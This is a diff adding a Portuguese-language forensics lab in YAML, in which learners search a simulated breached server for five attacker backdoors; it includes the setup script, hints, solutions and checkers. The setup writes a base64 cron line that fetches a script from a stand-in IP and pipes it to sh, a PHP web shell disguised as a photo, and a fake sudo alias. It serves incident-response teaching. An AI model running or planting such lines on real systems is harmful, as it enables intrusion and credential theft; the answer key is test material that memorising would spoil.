@@ -1,0 +1,50 @@
+texto: |
+  `~/evidencia` é a cópia da árvore de um servidor invadido em **12 de janeiro de 2026**. O invasor deixou cinco formas de voltar. A lista de chaves autorizadas pela empresa está em `~/chaves-oficiais.txt`, e a de serviços, em `~/servicos-oficiais.txt`.
+
+  Grave os caminhos **a partir** de `evidencia`, como `etc/hosts`. Não altere as provas.
+preparar: |
+  mkdir -p evidencia && cd evidencia && mkdir -p etc/{cron.d,cron.daily,systemd/system,profile.d,ssh} home/{ana,bruno,deploy}/.ssh home/ana/.cache root/.ssh usr/{bin,local/bin,lib} var/{spool/cron/crontabs,www/envios} tmp
+  k() { printf 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI%s %s\n' "$(printf %s "$1" | sha256sum | cut -c1-43)" "$2"; }
+  k ana ana@notebook > home/ana/.ssh/authorized_keys; k bruno bruno@mesa > home/bruno/.ssh/authorized_keys; { k ci pipeline@ci; k mal pipeline@ci; } > home/deploy/.ssh/authorized_keys; k ana ana@notebook > root/.ssh/authorized_keys
+  { k ana ana@notebook; k bruno bruno@mesa; k ci pipeline@ci; } > /home/aluno/chaves-oficiais.txt
+  echo '0 2 * * * root /usr/local/bin/backup.sh' > etc/cron.d/backup; echo '17 * * * * root /usr/sbin/logrotate /etc/logrotate.conf' > etc/cron.d/logrotate
+  echo '*/15 * * * * root echo Y3VybCAtcyBodHRwOi8vMjAzLjAuMTEzLjQ1L3ggfCBzaA== | base64 -d | sh' > etc/cron.d/sysstat
+  printf '#!/bin/sh\napt-get -qq update\n' > etc/cron.daily/apt; printf '#!/bin/bash\ntar -czf /var/backups/d.tgz /srv\n' > usr/local/bin/backup.sh
+  s() { printf '[Unit]\nDescription=%s\n[Service]\nExecStart=%s\n[Install]\nWantedBy=multi-user.target\n' "$2" "$3" > etc/systemd/system/$1.service; }
+  s loja 'Loja' /opt/loja/bin/loja; s fila 'Fila de pedidos' /opt/loja/bin/fila; s systemd-timesyncd-helper 'Network Time Helper' '/usr/lib/.x/tsd -q'; s node-exporter 'Metricas' /usr/local/bin/node_exporter
+  printf 'loja\nfila\nnode-exporter\n' > /home/aluno/servicos-oficiais.txt
+  printf 'root:x:0:0:root:/root:/bin/bash\nana:x:1000:1000::/home/ana:/bin/bash\nbruno:x:1001:1001::/home/bruno:/bin/bash\ndeploy:x:1002:1002::/home/deploy:/bin/bash\nloja:x:998:998::/opt/loja:/usr/sbin/nologin\n' > etc/passwd
+  for u in ana bruno deploy; do printf 'export PATH=$HOME/bin:$PATH\nalias ll="ls -l"\n' > home/$u/.bashrc; done; printf "alias sudo='\$HOME/.cache/.s'\n" >> home/bruno/.bashrc; printf 'alias s="sudo systemctl"\n' >> home/ana/.bashrc
+  echo 'export EDITOR=vim' > etc/profile.d/editor.sh; for i in 1 2 3 4 5 6; do head -c 400 /dev/urandom > var/www/envios/foto$i.jpg; done
+  { printf '\377\330\377\340'; echo '<?php system($_GET["c"]); ?>'; } > var/www/envios/foto7.jpg.php; for p in ls ps sudo ssh; do cp /bin/true usr/bin/$p; done
+  find . -exec touch -d '2025-10-03 10:00' {} +; for f in etc/cron.d/sysstat etc/systemd/system/systemd-timesyncd-helper.service home/deploy/.ssh/authorized_keys var/www/envios/foto7.jpg.php; do touch -d '2026-01-12 04:20 UTC' $f; done
+  chown -R aluno:aluno /home/aluno; chmod -R a-w /home/aluno/evidencia; find /home/aluno/evidencia -type d -exec chmod u+w {} +
+tarefas:
+  - titulo: A chave a mais
+    enunciado: Uma chave de SSH não está na lista oficial, embora use um nome conhecido. Grave em `~/1-chave.txt` o caminho do `authorized_keys` que a contém.
+    dica: O comentário no fim da linha não prova nada. Compare a chave em si, a segunda coluna, com `grep -vFf`.
+    solucao: |
+      cd ~/evidencia; awk '{print $2}' ~/chaves-oficiais.txt > /tmp/ok; for f in $(find . -name authorized_keys); do grep -qvFf /tmp/ok $f && echo ${f#./}; done > ~/1-chave.txt
+    verificar: '[ "$(xargs < $CASA/1-chave.txt | sed "s#^\./##")" = home/deploy/.ssh/authorized_keys ]'
+  - titulo: A tarefa agendada
+    enunciado: Uma tarefa agendada baixa e executa um programa. Grave em `~/2-destino.txt` o **endereço IP** que ela procura.
+    dica: "O comando está escondido em Base64. Decodifique com `echo TEXTO | base64 -d`, **sem** mandar para o `sh`."
+    solucao: grep -rh base64 ~/evidencia/etc/cron.d | grep -oE '[A-Za-z0-9+/]{20,}={0,2}' | base64 -d | grep -oE '[0-9]+(\.[0-9]+){3}' > ~/2-destino.txt
+    verificar: '[ "$(tr -d "[:space:]" < $CASA/2-destino.txt)" = 203.0.113.45 ]'
+  - titulo: O serviço disfarçado
+    enunciado: Um serviço em `etc/systemd/system` não está na lista oficial. Grave em `~/3-programa.txt` o caminho do **programa** que ele executa, sem os argumentos.
+    dica: Compare os nomes com `~/servicos-oficiais.txt` e leia o `ExecStart`.
+    solucao: |
+      cd ~/evidencia/etc/systemd/system; for f in *.service; do grep -qxF "${f%.service}" ~/servicos-oficiais.txt || sed -nE 's/^ExecStart=([^ ]+).*/\1/p' $f; done > ~/3-programa.txt
+    verificar: '[ "$(tr -d "[:space:]" < $CASA/3-programa.txt)" = /usr/lib/.x/tsd ]'
+  - titulo: O sudo falso
+    enunciado: Uma pessoa entrega a senha a um programa falso toda vez que usa o `sudo`. Grave o nome da **conta** dela em `~/4-conta.txt`.
+    dica: "Procure `alias sudo=` nos arquivos de perfil. Um atalho que **usa** o sudo é normal."
+    solucao: cd ~/evidencia/home; grep -l 'alias sudo=' */.bashrc | cut -d/ -f1 > ~/4-conta.txt
+    verificar: '[ "$(tr -d "[:space:]" < $CASA/4-conta.txt)" = bruno ]'
+  - titulo: O que mais mudou naquele dia?
+    enunciado: Grave em `~/5-mudancas.txt`, em ordem alfabética, todos os arquivos com data de modificação em **12/01/2026 (UTC)**. Um deles é a quinta forma de voltar, no meio das fotos.
+    dica: "`TZ=UTC find . -type f -newermt '2026-01-12' ! -newermt '2026-01-13'`"
+    solucao: cd ~/evidencia; TZ=UTC find . -type f -newermt '2026-01-12' ! -newermt '2026-01-13' | sed 's#^\./##' | LC_ALL=C sort > ~/5-mudancas.txt
+    verificar: |
+      [ "$(sed 's#^\./##' $CASA/5-mudancas.txt | LC_ALL=C sort)" = "$(printf 'etc/cron.d/sysstat\netc/systemd/system/systemd-timesyncd-helper.service\nhome/deploy/.ssh/authorized_keys\nvar/www/envios/foto7.jpg.php')" ]
